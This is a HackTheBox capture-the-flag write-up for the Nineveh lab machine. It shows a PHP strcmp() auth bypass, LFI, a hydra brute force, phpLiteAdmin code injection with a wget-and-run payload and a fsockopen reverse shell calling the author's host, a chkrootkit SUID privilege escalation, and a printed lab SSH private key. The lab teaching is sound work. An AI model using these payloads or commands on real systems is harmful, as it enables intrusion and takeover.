@@ -1,0 +1,481 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <link rel="canonical" href="https://ribeir.in/writeups/htb/nineveh.html" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="icon" href="/favicon.ico" sizes="any">
+    <link rel="apple-touch-icon" href="/images/gaules_anao.jpeg">
+    <title>[HTB] Nineveh - ribeir.in</title>
+    <link rel="stylesheet" href="../../css/style.css">
+</head>
+<body>
+    <div class="container">
+        <div data-component="header" data-base-path="../../"></div>
+
+        <main>
+            <article class="content">
+                <a class="back-link" href="../hackthebox.html">← hackthebox</a>
+
+                <div class="article-head">
+                    <span class="badge badge-htb">HTB</span>
+                    <span class="diff diff-medium">medium</span>
+                    <span class="article-cat">· linux / web</span>
+                </div>
+
+                <h1>Nineveh</h1>
+
+                <div class="info-grid">
+                    <div class="info-cell"><span class="info-label">platform</span><span class="info-val">HackTheBox</span></div>
+                    <div class="info-cell"><span class="info-label">machine</span><span class="info-val">Nineveh</span></div>
+                    <div class="info-cell"><span class="info-label">category</span><span class="info-val">Web</span></div>
+                    <div class="info-cell"><span class="info-label">os</span><span class="info-val">Linux</span></div>
+                </div>
+
+                <div class="tags">
+                    <span class="tag">strcmp() type juggling auth bypass (password[])</span>
+                    <span class="tag">lfi via substring check and php path normalization</span>
+                    <span class="tag">phpliteadmin 1.9 password brute force (hydra)</span>
+                    <span class="tag">phpliteadmin 1.9 php code injection (edb 24044)</span>
+                    <span class="tag">ssh key hidden in a png (appended tar)</span>
+                    <span class="tag">chkrootkit 0.49 local privesc (cve-2014-0476)</span>
+                </div>
+
+                <img src="../../images/hackthebox/nineveh/index.png" alt="Nineveh Machine" style="max-width: 100%; margin-bottom: 20px;">
+
+
+                <h2>Recon</h2>
+
+                <p>Starting with <code>nmap</code>. Only HTTP on 80 and HTTPS on 443 answer, both Apache 2.4.18 on Ubuntu. Every other port is filtered, SSH included. The TLS certificate gives away the hostname, <strong>nineveh.htb</strong>, which goes into <code>/etc/hosts</code>.</p>
+
+                <pre><code># Nmap 7.98 scan initiated Tue Dec  1 14:27:19 2026 as: nmap -Pn -v -T5 --min-rate 2000 -oN nmap -sSVC -p- 10.129.109.194
+Nmap scan report for 10.129.109.194
+Host is up (0.15s latency).
+Not shown: 65533 filtered tcp ports (no-response)
+PORT    STATE SERVICE  VERSION
+80/tcp  open  http     Apache httpd 2.4.18 ((Ubuntu))
+|_http-server-header: Apache/2.4.18 (Ubuntu)
+|_http-title: Site doesn't have a title (text/html).
+| http-methods:
+|_  Supported Methods: OPTIONS GET HEAD POST
+443/tcp open  ssl/http Apache httpd 2.4.18 ((Ubuntu))
+|_http-title: Site doesn't have a title (text/html).
+| http-methods:
+|_  Supported Methods: OPTIONS GET HEAD POST
+| ssl-cert: Subject: commonName=nineveh.htb/organizationName=HackTheBox Ltd/stateOrProvinceName=Athens/countryName=GR
+| Issuer: commonName=nineveh.htb/organizationName=HackTheBox Ltd/stateOrProvinceName=Athens/countryName=GR
+| Public Key type: rsa
+| Public Key bits: 2048
+| Signature Algorithm: sha256WithRSAEncryption
+| Not valid before: 2017-07-01T15:03:30
+| Not valid after:  2018-07-01T15:03:30
+| MD5:     d182 94b8 0210 7992 bf01 e802 b26f 8639
+| SHA-1:   2275 b03e 27bd 1226 fdaa 8b0f 6de9 84f0 113b 42c0
+|_SHA-256: 69f4 3953 c229 b1d7 e136 d4c5 46f9 500d 8400 bb86 49a6 2a33 69f3 db25 8b96 3fe5
+|_http-server-header: Apache/2.4.18 (Ubuntu)
+| tls-alpn:
+|_  http/1.1
+|_ssl-date: TLS randomness does not represent time
+
+Read data files from: /usr/bin/../share/nmap
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+# Nmap done at Tue Dec  1 14:28:47 2026 -- 1 IP address (1 host up) scanned in 87.42 seconds
+
+[Nineveh] curl https://10.129.109.194
+curl: (60) SSL: certificate subject name 'nineveh.htb' does not match target hostname '10.129.109.194'
+More details here: https://curl.se/docs/sslcerts.html
+
+curl failed to verify the legitimacy of the server and therefore could not
+establish a secure connection to it. To learn more about this situation and
+how to fix it, please visit the webpage mentioned above.</code></pre>
+
+                <p>The two ports serve different document roots, so I fuzz both. Port 80 has a <code>/department</code> directory:</p>
+
+                <pre><code>[Nineveh] ffuf -u 'http://nineveh.htb/FUZZ' -mc all -t 100 -w /usr/share/wordlists/SecLists/Discovery/Web-Content/raft-large-directories-lowercase.txt -fw 24,25
+
+        /'___\  /'___\           /'___\
+       /\ \__/ /\ \__/  __  __  /\ \__/
+       \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\
+        \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/
+         \ \_\   \ \_\  \ \____/  \ \_\
+          \/_/    \/_/   \/___/    \/_/
+
+       v2.1.0-dev
+________________________________________________
+
+ :: Method           : GET
+ :: URL              : http://nineveh.htb/FUZZ
+ :: Wordlist         : FUZZ: /usr/share/wordlists/SecLists/Discovery/Web-Content/raft-large-directories-lowercase.txt
+ :: Follow redirects : false
+ :: Calibration      : false
+ :: Timeout          : 10
+ :: Threads          : 100
+ :: Matcher          : Response status: all
+ :: Filter           : Response words: 24,25
+________________________________________________
+
+department              [Status: 301, Size: 315, Words: 20, Lines: 10, Duration: 145ms]</code></pre>
+
+                <p>And port 443 has a <code>/db</code> directory, which is a <strong>phpLiteAdmin v1.9</strong> login (a single PHP file that manages SQLite databases, protected only by a password):</p>
+
+                <pre><code>[Nineveh] ffuf -u 'https://nineveh.htb/FUZZ' -mc all -t 100 -w /usr/share/wordlists/SecLists/Discovery/Web-Content/raft-large-directories-lowercase.txt -fw 24,25
+
+        /'___\  /'___\           /'___\
+       /\ \__/ /\ \__/  __  __  /\ \__/
+       \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\
+        \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/
+         \ \_\   \ \_\  \ \____/  \ \_\
+          \/_/    \/_/   \/___/    \/_/
+
+       v2.1.0-dev
+________________________________________________
+
+ :: Method           : GET
+ :: URL              : https://nineveh.htb/FUZZ
+ :: Wordlist         : FUZZ: /usr/share/wordlists/SecLists/Discovery/Web-Content/raft-large-directories-lowercase.txt
+ :: Follow redirects : false
+ :: Calibration      : false
+ :: Timeout          : 10
+ :: Threads          : 100
+ :: Matcher          : Response status: all
+ :: Filter           : Response words: 24,25
+________________________________________________
+
+db                      [Status: 301, Size: 309, Words: 20, Lines: 10, Duration: 151ms]</code></pre>
+
+                <h2>Port 80: /department</h2>
+
+                <h3>strcmp() type juggling on the login</h3>
+
+                <p><code>/department/login.php</code> is a plain username and password form. Sending the password as an array instead of a string (<code>password[]=admin</code>) gets me redirected straight to <code>manage.php</code>:</p>
+
+                <pre><code>POST /department/login.php HTTP/1.1
+Host: nineveh.htb
+Content-Length: 31
+Cache-Control: max-age=0
+Upgrade-Insecure-Requests: 1
+Content-Type: application/x-www-form-urlencoded
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:134.0) Gecko/20100101 Firefox/134.0
+Origin: http://nineveh.htb
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/jxl,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+Referer: http://nineveh.htb/department/login.php
+Accept-Encoding: gzip, deflate, br
+Accept-Language: en-US,en;q=0.9
+Cookie: PHPSESSID=jfjl3o8llmfl7t5h3vi7pq3n80
+Connection: keep-alive
+
+username=admin&amp;password[]=admin
+
+HTTP/1.1 302 Found
+Date: Tue, 01 Dec 2026 17:48:24 GMT
+Server: Apache/2.4.18 (Ubuntu)
+Expires: Thu, 19 Nov 1981 08:52:00 GMT
+Cache-Control: no-store, no-cache, must-revalidate
+Pragma: no-cache
+Location: manage.php
+Content-Length: 0
+Keep-Alive: timeout=5, max=100
+Connection: Keep-Alive
+Content-Type: text/html; charset=UTF-8</code></pre>
+
+                <p>The response body leaks why it works: <code>strcmp() expects parameter 1 to be string, array given in /var/www/html/department/login.php on line 13</code>. The password check is a <code>strcmp()</code> against a hardcoded value with a loose comparison. When <code>strcmp()</code> receives an array it emits a warning and returns <code>NULL</code>, and in PHP 7 <code>NULL == 0</code> is true, so the "passwords match" branch is taken without knowing the password. A strict <code>=== 0</code> (or <code>hash_equals()</code>) would have closed it.</p>
+
+                <img src="../../images/hackthebox/nineveh/type_juggling.png" alt="password[] array sent to login.php, 302 to manage.php with the strcmp() warning" style="max-width: 100%; margin: 20px 0;">
+
+                <h3>LFI in manage.php</h3>
+
+                <p>The panel is mostly "under construction", but the <strong>Notes</strong> link loads a text file through a parameter:</p>
+
+                <pre><code>GET /department/manage.php?notes=files/ninevehNotes.txt HTTP/1.1
+Host: nineveh.htb
+Upgrade-Insecure-Requests: 1
+User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/158.0.0.0 Safari/537.36
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/jxl,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+Referer: http://nineveh.htb/department/manage.php
+Accept-Encoding: gzip, deflate, br
+Accept-Language: en-US,en;q=0.9
+Cookie: PHPSESSID=jfjl3o8llmfl7t5h3vi7pq3n80
+Connection: keep-alive
+
+
+
+&lt;li&gt;Have you fixed the login page yet! hardcoded username and password is really bad idea!&lt;/li&gt;
+&lt;li&gt;check your serect folder to get in! figure it out! this is your challenge&lt;/li&gt;
+&lt;li&gt;Improve the db interface.
+&lt;small&gt;~amrois</code></pre>
+
+                <img src="../../images/hackthebox/nineveh/notes.png" alt="manage.php rendering files/ninevehNotes.txt with the notes from amrois" style="max-width: 100%; margin: 20px 0;">
+
+                <p>The notes confirm the hardcoded login, mention a "secret folder" and the "db interface", and give a username, <strong>amrois</strong>. A file path in a parameter is an obvious LFI candidate, so I start breaking it. Passing an array again makes PHP print the functions the value goes through before it is used:</p>
+
+                <pre><code>GET /department/manage.php?notes[]=
+
+&lt;br /&gt;
+&lt;b&gt;Warning&lt;/b&gt;:  strlen() expects parameter 1 to be string, array given in &lt;b&gt;/var/www/html/department/manage.php&lt;/b&gt; on line &lt;b&gt;25&lt;/b&gt;&lt;br /&gt;
+&lt;br /&gt;
+&lt;b&gt;Warning&lt;/b&gt;:  basename() expects parameter 1 to be string, array given in &lt;b&gt;/var/www/html/department/manage.php&lt;/b&gt; on line &lt;b&gt;27&lt;/b&gt;&lt;br /&gt;
+&lt;br /&gt;
+&lt;b&gt;Warning&lt;/b&gt;:  strpos() expects parameter 1 to be string, array given in &lt;b&gt;/var/www/html/department/manage.php&lt;/b&gt; on line &lt;b&gt;28&lt;/b&gt;&lt;br /&gt;</code></pre>
+
+                <p>So there is a length check and a <code>strpos()</code> substring check, but nothing that normalizes the path. Keeping <code>files/ninevehNotes.txt</code> at the start and appending traversal sequences passes the checks, and the error message shows the sink is a raw <code>include()</code>:</p>
+
+                <pre><code>GET /department/manage.php?notes=files/ninevehNotes.txt../../../../../../../
+
+Warning&lt;/b&gt;:  include(files/ninevehNotes.txt../../../../../../../): failed to open stream: No such file or directory in &lt;b&gt;/var/www/html/department/manage.php&lt;/b&gt; on line &lt;b&gt;31&lt;/b&gt;&lt;br /&gt;
+&lt;br /&gt;
+&lt;b&gt;Warning&lt;/b&gt;:  include(): Failed opening 'files/ninevehNotes.txt../../../../../../../' for inclusion (include_path='.:/usr/share/php') in &lt;b&gt;/var/www/html/department/manage.php&lt;/b&gt; on line &lt;b&gt;31&lt;/b&gt;</code></pre>
+
+                <p>Pointing it at a real file works:</p>
+
+                <pre><code>GET /department/manage.php?notes=files/ninevehNotes.txt../../../../../../../etc/passwd
+
+&lt;pre&gt;root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+bin:x:2:2:bin:/bin:/usr/sbin/nologin
+sys:x:3:3:sys:/dev:/usr/sbin/nologin
+sync:x:4:65534:sync:/bin:/bin/sync
+games:x:5:60:games:/usr/games:/usr/sbin/nologin
+man:x:6:12:man:/var/cache/man:/usr/sbin/nologin
+lp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin
+mail:x:8:8:mail:/var/mail:/usr/sbin/nologin
+news:x:9:9:news:/var/spool/news:/usr/sbin/nologin
+uucp:x:10:10:uucp:/var/spool/uucp:/usr/sbin/nologin
+proxy:x:13:13:proxy:/bin:/usr/sbin/nologin
+www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+backup:x:34:34:backup:/var/backups:/usr/sbin/nologin
+list:x:38:38:Mailing List Manager:/var/list:/usr/sbin/nologin
+irc:x:39:39:ircd:/var/run/ircd:/usr/sbin/nologin
+gnats:x:41:41:Gnats Bug-Reporting System (admin):/var/lib/gnats:/usr/sbin/nologin
+nobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin
+systemd-timesync:x:100:102:systemd Time Synchronization,,,:/run/systemd:/bin/false
+systemd-network:x:101:103:systemd Network Management,,,:/run/systemd/netif:/bin/false
+systemd-resolve:x:102:104:systemd Resolver,,,:/run/systemd/resolve:/bin/false
+systemd-bus-proxy:x:103:105:systemd Bus Proxy,,,:/run/systemd:/bin/false
+syslog:x:104:108::/home/syslog:/bin/false
+_apt:x:105:65534::/nonexistent:/bin/false
+lxd:x:106:65534::/var/lib/lxd/:/bin/false
+mysql:x:107:111:MySQL Server,,,:/nonexistent:/bin/false
+messagebus:x:108:112::/var/run/dbus:/bin/false
+uuidd:x:109:113::/run/uuidd:/bin/false
+dnsmasq:x:110:65534:dnsmasq,,,:/var/lib/misc:/bin/false
+amrois:x:1000:1000:,,,:/home/amrois:/bin/bash
+sshd:x:111:65534::/var/run/sshd:/usr/sbin/nologin
+&lt;/pre&gt;</code></pre>
+
+                <p>The traversal goes through <code>ninevehNotes.txt..</code>, a directory that does not exist. That still works because PHP resolves relative <code>include()</code> paths itself and collapses each <code>..</code> lexically before touching the filesystem, so <code>files/ninevehNotes.txt..</code> followed by <code>..</code> simply cancels out. Counting from <code>/var/www/html/department</code>, five <code>../</code> after the bogus component land in <code>/var</code>.</p>
+
+                <h2>Port 443: phpLiteAdmin</h2>
+
+                <p>The array trick does not bypass phpLiteAdmin; it only produces a <code>rand()</code> warning, but that warning leaks the document root of the HTTPS vhost, <code>/var/www/ssl</code>:</p>
+
+                <pre><code>POST /db/index.php HTTP/1.1
+Host: nineveh.htb
+Cookie: PHPSESSID=k4imomd9lbebpa6ri816agll81
+Content-Length: 58
+Cache-Control: max-age=0
+Sec-Ch-Ua: "Not.A/Brand";v="24", "Chromium";v="158"
+Sec-Ch-Ua-Mobile: ?0
+Sec-Ch-Ua-Platform: "Linux"
+Upgrade-Insecure-Requests: 1
+User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/158.0.0.0 Safari/537.36
+Origin: null
+Content-Type: application/x-www-form-urlencoded
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/jxl,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+Sec-Fetch-Site: none
+Sec-Fetch-Mode: navigate
+Sec-Fetch-User: ?1
+Sec-Fetch-Dest: document
+Accept-Encoding: gzip, deflate, br
+Accept-Language: en-US,en;q=0.9
+Priority: u=0, i
+Connection: keep-alive
+
+password[]=admin&amp;remember=yes&amp;login=Log+In&amp;proc_login=true
+
+
+&lt;b&gt;Warning&lt;/b&gt;:  rand() expects parameter 2 to be integer, float given in &lt;b&gt;/var/www/ssl/db/index.php&lt;/b&gt; on line &lt;b&gt;114&lt;/b&gt;&lt;br /&gt;</code></pre>
+
+                <p>Both vhosts live on the same filesystem and run as the same user, so the port 80 LFI can reach the port 443 files. Including phpLiteAdmin through it shows the file gets executed, not just read:</p>
+
+                <pre><code>GET /department/manage.php?notes=files/ninevehNotes.txt../../../../../ssl/db/index.php HTTP/1.1
+
+&lt;pre&gt;
+&lt;pre&gt;&lt;br /&gt;
+&lt;b&gt;Notice&lt;/b&gt;:  A session had already been started - ignoring session_start() in &lt;b&gt;/var/www/ssl/db/index.php&lt;/b&gt; on line &lt;b&gt;99&lt;/b&gt;&lt;br /&gt;</code></pre>
+
+                <p>That gives the plan. phpLiteAdmin 1.9 has a well known code injection (<a href="https://www.exploit-db.com/exploits/24044">EDB 24044</a>): it lets you create a database with any name, including one ending in <code>.php</code>, and a SQLite database is a single file that stores text values as plain bytes. If a column default value contains PHP code, that code ends up inside the database file. phpLiteAdmin is not a way to run it here (the databases are stored outside the webroot), but the LFI is: <code>include()</code> parses any file for <code>&lt;?php</code> tags and ignores the binary SQLite bytes around them.</p>
+
+                <h3>Brute forcing the password</h3>
+
+                <p>The exploit needs a logged in session. The default phpLiteAdmin password, <code>admin</code>, does not work, so I brute force it with <code>hydra</code>. phpLiteAdmin has no username field, but hydra requires a login, so <code>-l none</code> is a placeholder that is never sent:</p>
+
+                <pre><code>[Nineveh] hydra -l none -P /usr/share/wordlists/rockyou.txt -t 32 nineveh.htb https-post-form "/db/index.php:password=^PASS^&amp;remember=yes&amp;login=Log+In&amp;proc_login=true:Incorrect password"
+Hydra v9.6 (c) 2023 by van Hauser/THC &amp; David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-12-01 15:50:44
+[DATA] max 32 tasks per 1 server, overall 32 tasks, 14344398 login tries (l:1/p:14344398), ~448263 tries per task
+[DATA] attacking http-post-forms://nineveh.htb:443/db/index.php:password=^PASS^&amp;remember=yes&amp;login=Log+In&amp;proc_login=true:Incorrect password
+[STATUS] 1280.00 tries/min, 1280 tries in 00:01h, 14343118 to do in 186:46h, 32 active
+[443][http-post-form] host: nineveh.htb   login: none   password: password123
+1 of 1 target successfully completed, 1 valid password found
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-12-01 15:51:52</code></pre>
+
+                <p><code>password123</code> logs in. The existing <code>test</code> database already shows where the files go: <strong>Path to database: /var/tmp/test</strong>.</p>
+
+                <img src="../../images/hackthebox/nineveh/phpliteadmin_bruteforce.png" alt="phpLiteAdmin v1.9 logged in, test database stored in /var/tmp" style="max-width: 100%; margin: 20px 0;">
+
+                <h3>PHP in a SQLite file, executed through the LFI</h3>
+
+                <p>The steps in phpLiteAdmin:</p>
+
+                <ol>
+                    <li>Create a new database named <code>shell.php</code>. Switching to it shows <code>Path to database: /var/tmp/shell.php</code>.</li>
+                    <li>Create a table <code>shell</code> with one field.</li>
+                    <li>Name the field <code>shell</code>, type <code>TEXT</code>, and set its default value to the PHP payload below.</li>
+                </ol>
+
+                <p>The payload fetches a reverse shell from my HTTP server and runs it with the PHP CLI:</p>
+
+                <pre><code>&lt;?php system("wget 10.10.14.241:8000/rev.php -O /tmp/shell.php; php /tmp/shell.php"); ?&gt;
+
+[Nineveh] cat rev.php
+&lt;?php $sock=fsockopen("10.10.14.241",35337); exec("/bin/sh -i &lt;&amp;3 &gt;&amp;3 2&gt;&amp;3");?&gt;</code></pre>
+
+                <p>Then I trigger it from port 80. Five <code>../</code> after the bogus component resolve to <code>/var/tmp/shell.php</code>, the database file:</p>
+
+                <pre><code>GET /department/manage.php?notes=files/ninevehNotes.txt../../../../../../tmp/shell.php
+
+[Nineveh] python3 -m http.server
+Serving HTTP on 0.0.0.0 port 8000 (http://0.0.0.0:8000/) ...
+10.129.109.194 - - [01/Dec/2026 16:31:56] "GET /rev.php HTTP/1.1" 200 -
+
+[Nineveh] nc -lnvp 35337
+Listening on 0.0.0.0 35337
+Connection received on 10.129.109.194 42904
+/bin/sh: 0: can't access tty; job control turned off
+$ id
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+$</code></pre>
+
+                <h2>Privilege Escalation</h2>
+
+                <h3>www-data to root: chkrootkit (CVE-2014-0476)</h3>
+
+                <p>From the <code>www-data</code> shell, <code>pspy</code> shows a root cron job running <code>/root/vulnScan.sh</code>, which in turn runs <code>chkrootkit</code>:</p>
+
+                <pre><code>www-data@nineveh:/tmp$ ./pspy64
+pspy - version: v1.2.1 - Commit SHA: f9e6a1590a4312b9faa093d8dc84e19567977a6d
+
+
+     ██▓███    ██████  ██▓███ ▓██   ██▓
+    ▓██░  ██▒▒██    ▒ ▓██░  ██▒▒██  ██▒
+    ▓██░ ██▓▒░ ▓██▄   ▓██░ ██▓▒ ▒██ ██░
+    ▒██▄█▓▒ ▒  ▒   ██▒▒██▄█▓▒ ▒ ░ ▐██▓░
+    ▒██▒ ░  ░▒██████▒▒▒██▒ ░  ░ ░ ██▒▓░
+    ▒▓▒░ ░  ░▒ ▒▓▒ ▒ ░▒▓▒░ ░  ░  ██▒▒▒
+    ░▒ ░     ░ ░▒  ░ ░░▒ ░     ▓██ ░▒░
+    ░░       ░  ░  ░  ░░       ▒ ▒ ░░
+                   ░           ░ ░
+                               ░ ░
+
+Config: Printing events (colored=true): processes=true | file-system-events=false ||| Scanning for processes every 100ms and on inotify events ||| Watching directories: [/usr /tmp /etc /home /var /opt] (recursive) | [] (non-recursive)
+Draining file system events due to startup...
+done
+
+2026/12/01 13:45:44 CMD: UID=0     PID=1      | /sbin/init
+2026/12/01 13:46:01 CMD: UID=0     PID=13384  | /bin/bash /root/vulnScan.sh
+2026/12/01 13:46:01 CMD: UID=0     PID=13383  | /bin/bash /root/vulnScan.sh
+2026/12/01 13:46:01 CMD: UID=0     PID=13382  | /bin/sh -c /root/vulnScan.sh
+2026/12/01 13:46:01 CMD: UID=0     PID=13381  | /usr/sbin/CRON -f
+2026/12/01 13:46:01 CMD: UID=0     PID=13386  | /bin/sh /usr/bin/chkrootkit</code></pre>
+
+                <p><strong>CVE-2014-0476</strong> is a local privilege escalation in chkrootkit 0.49 and earlier. Its <code>slapper()</code> check builds a list of suspicious files that includes <code>/tmp/update</code>, then loops over them with this line:</p>
+
+                <pre><code>for i in ${SLAPPER_FILES}; do
+   if [ -f ${i} ]; then
+      file_port=$file_port $i
+      STATUS=1
+   fi
+done</code></pre>
+
+                <p>The author meant to append <code>$i</code> to <code>file_port</code>, but without quotes the shell parses <code>file_port=$file_port $i</code> as "set the variable <code>file_port</code> for the duration of one command, and that command is <code>$i</code>". So every listed file that exists gets executed, and chkrootkit runs as root. <code>/tmp</code> is world writable, so any user can plant <code>/tmp/update</code>. Mine just makes <code>bash</code> SUID. Once the cron fires the bit is set, and <code>bash -p</code> keeps the root euid:</p>
+
+                <pre><code>www-data@nineveh:/tmp$ cat update
+#!/bin/sh
+chmod u+s /bin/bash
+www-data@nineveh:/tmp$ chmod +x /tmp/update
+www-data@nineveh:/tmp$ ls -la /bin/bash
+-rwxr-xr-x 1 root root 1037528 Jun 24  2016 /bin/bash
+www-data@nineveh:/tmp$ ls -la /bin/bash
+-rwsr-xr-x 1 root root 1037528 Jun 24  2016 /bin/bash
+www-data@nineveh:/tmp$ /bin/bash -p
+bash-4.3# id
+uid=33(www-data) gid=33(www-data) euid=0(root) groups=33(www-data)
+bash-4.3#</code></pre>
+
+                <blockquote>
+                    <strong>Note:</strong> going straight from <code>www-data</code> to root works, but it is not the intended path. The box expects you to pivot from <code>www-data</code> to <code>amrois</code> first, using an SSH key hidden on the HTTPS side, and only then abuse chkrootkit.
+                </blockquote>
+
+                <h3>The intended path: www-data to amrois through an SSH key inside a PNG</h3>
+
+                <p>The note about the "secret folder" points at the HTTPS document root. It has a <code>secure_notes</code> directory holding a single image, <code>nineveh.png</code>. Running <code>strings</code> on it shows that the PNG is not just a PNG: a tar archive has been appended after the image data, and the archive holds a private RSA key and the matching public key for <strong>amrois</strong>. Image viewers stop at the PNG end marker and ignore the trailing bytes, so the file looks like a normal picture in a browser.</p>
+
+                <pre><code>www-data@nineveh:/tmp$ strings /var/www/ssl/secure_notes/nineveh.png
+-----BEGIN RSA PRIVATE KEY-----
+MIIEowIBAAKCAQEAri9EUD7bwqbmEsEpIeTr2KGP/wk8YAR0Z4mmvHNJ3UfsAhpI
+H9/Bz1abFbrt16vH6/jd8m0urg/Em7d/FJncpPiIH81JbJ0pyTBvIAGNK7PhaQXU
+PdT9y0xEEH0apbJkuknP4FH5Zrq0nhoDTa2WxXDcSS1ndt/M8r+eTHx1bVznlBG5
+FQq1/wmB65c8bds5tETlacr/15Ofv1A2j+vIdggxNgm8A34xZiP/WV7+7mhgvcnI
+3oqwvxCI+VGhQZhoV9Pdj4+D4l023Ub9KyGm40tinCXePsMdY4KOLTR/z+oj4sQT
+X+/1/xcl61LADcYk0Sw42bOb+yBEyc1TTq1NEQIDAQABAoIBAFvDbvvPgbr0bjTn
+KiI/FbjUtKWpWfNDpYd+TybsnbdD0qPw8JpKKTJv79fs2KxMRVCdlV/IAVWV3QAk
+FYDm5gTLIfuPDOV5jq/9Ii38Y0DozRGlDoFcmi/mB92f6s/sQYCarjcBOKDUL58z
+GRZtIwb1RDgRAXbwxGoGZQDqeHqaHciGFOugKQJmupo5hXOkfMg/G+Ic0Ij45uoR
+JZecF3lx0kx0Ay85DcBkoYRiyn+nNgr/APJBXe9Ibkq4j0lj29V5dT/HSoF17VWo
+9odiTBWwwzPVv0i/JEGc6sXUD0mXevoQIA9SkZ2OJXO8JoaQcRz628dOdukG6Utu
+Bato3bkCgYEA5w2Hfp2Ayol24bDejSDj1Rjk6REn5D8TuELQ0cffPujZ4szXW5Kb
+ujOUscFgZf2P+70UnaceCCAPNYmsaSVSCM0KCJQt5klY2DLWNUaCU3OEpREIWkyl
+1tXMOZ/T5fV8RQAZrj1BMxl+/UiV0IIbgF07sPqSA/uNXwx2cLCkhucCgYEAwP3b
+vCMuW7qAc9K1Amz3+6dfa9bngtMjpr+wb+IP5UKMuh1mwcHWKjFIF8zI8CY0Iakx
+DdhOa4x+0MQEtKXtgaADuHh+NGCltTLLckfEAMNGQHfBgWgBRS8EjXJ4e55hFV89
+P+6+1FXXA1r/Dt/zIYN3Vtgo28mNNyK7rCr/pUcCgYEAgHMDCp7hRLfbQWkksGzC
+fGuUhwWkmb1/ZwauNJHbSIwG5ZFfgGcm8ANQ/Ok2gDzQ2PCrD2Iizf2UtvzMvr+i
+tYXXuCE4yzenjrnkYEXMmjw0V9f6PskxwRemq7pxAPzSk0GVBUrEfnYEJSc/MmXC
+iEBMuPz0RAaK93ZkOg3Zya0CgYBYbPhdP5FiHhX0+7pMHjmRaKLj+lehLbTMFlB1
+MxMtbEymigonBPVn56Ssovv+bMK+GZOMUGu+A2WnqeiuDMjB99s8jpjkztOeLmPh
+PNilsNNjfnt/G3RZiq1/Uc+6dFrvO/AIdw+goqQduXfcDOiNlnr7o5c0/Shi9tse
+i6UOyQKBgCgvck5Z1iLrY1qO5iZ3uVr4pqXHyG8ThrsTffkSVrBKHTmsXgtRhHoc
+il6RYzQV/2ULgUBfAwdZDNtGxbu5oIUB938TCaLsHFDK6mSTbvB/DywYYScAWwF7
+fw4LVXdQMjNJC3sn3JaqY1zJkE4jXlZeNQvCx4ZadtdJD9iO+EUG
+-----END RSA PRIVATE KEY-----
+secret/nineveh.pub
+0000644
+0000041
+0000041
+00000000620
+13126060277
+014541
+ustar
+www-data
+www-data
+ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQCuL0RQPtvCpuYSwSkh5OvYoY//CTxgBHRniaa8c0ndR+wCGkgf38HPVpsVuu3Xq8fr+N3ybS6uD8Sbt38Umdyk+IgfzUlsnSnJMG8gAY0rs+FpBdQ91P3LTEQQfRqlsmS6Sc/gUflmurSeGgNNrZbFcNxJLWd238zyv55MfHVtXOeUEbkVCrX/CYHrlzxt2zm0ROVpyv/Xk5+/UDaP68h2CDE2CbwDfjFmI/9ZXv7uaGC9ycjeirC/EIj5UaFBmGhX092Pj4PiXTbdRv0rIabjS2KcJd4+wx1jgo4tNH/P6iPixBNf7/X/FyXrUsANxiTRLDjZs5v7IETJzVNOrU0R amrois@nineveh.htb</code></pre>
+
+                <p>The <code>ustar</code> magic, the octal mode and size fields and the <code>secret/nineveh.pub</code> entry name are the tar headers. With that key I log in as <code>amrois</code>, and from there the root step is exactly the same chkrootkit abuse shown above: plant an executable <code>/tmp/update</code>, wait for the root cron to run chkrootkit, and use the SUID <code>bash -p</code>.</p>
+
+                <div class="article-eof">
+                    <div class="eof-line">─────────────────────────────────────</div>
+                    <div class="eof-title">HackTheBox // Nineveh</div>
+                    <div class="eof-author">ribeir.in</div>
+                    <div class="eof-line">─────────────────────────────────────</div>
+                </div>
+            </article>
+
+        </main>
+
+        <div data-component="footer" data-base-path="../../"></div>
+    </div>
+
+    <script src="../../js/main.js"></script>
+</body>
+</html>
